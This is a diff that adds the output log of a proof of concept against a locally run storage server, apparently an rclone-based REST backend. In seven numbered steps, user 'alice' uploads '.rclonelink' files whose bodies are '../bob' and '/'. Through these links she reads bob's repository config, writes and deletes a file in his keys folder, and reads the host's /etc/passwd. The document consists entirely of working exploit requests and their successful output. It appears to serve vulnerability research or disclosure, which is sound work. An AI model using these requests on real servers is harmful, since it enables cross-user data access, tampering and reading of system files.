@@ -1,0 +1,41 @@
+== 1. Control: alice asks for /bob/config directly (expect 403)
+
+> http://127.0.0.1:8094/bob/config
+Forbidden
+
+[HTTP 403]
+
+== 2. alice uploads /alice/poc1062636.rclonelink with body ../bob (expect 200)
+
+> -X POST --data-binary ../bob http://127.0.0.1:8094/alice/poc1062636.rclonelink
+
+[HTTP 200]
+
+== 3. alice reads bob's repository config through the link (expect 200 and the config)
+
+> http://127.0.0.1:8094/alice/poc1062636/config
+bob-repository-config-canary-5512
+[HTTP 200]
+
+== 4. alice writes a file into bob's keys folder through the link (expect 200)
+
+> -X POST --data-binary written-by-alice http://127.0.0.1:8094/alice/poc1062636/keys/poc1062636
+
+[HTTP 200]
+
+== 5. alice deletes that file again through the link (expect 200)
+
+> -X DELETE http://127.0.0.1:8094/alice/poc1062636/keys/poc1062636
+
+[HTTP 200]
+
+== 6. alice uploads /alice/poc1062636root.rclonelink with body / (expect 200)
+
+> -X POST --data-binary / http://127.0.0.1:8094/alice/poc1062636root.rclonelink
+
+[HTTP 200]
+
+== 7. alice reads /etc/passwd of the server host through the link (expect 200; first line shown)
+
+> GET http://127.0.0.1:8094/alice/poc1062636root/etc/passwd
+root:x:0:0:root:/root:/bin/sh
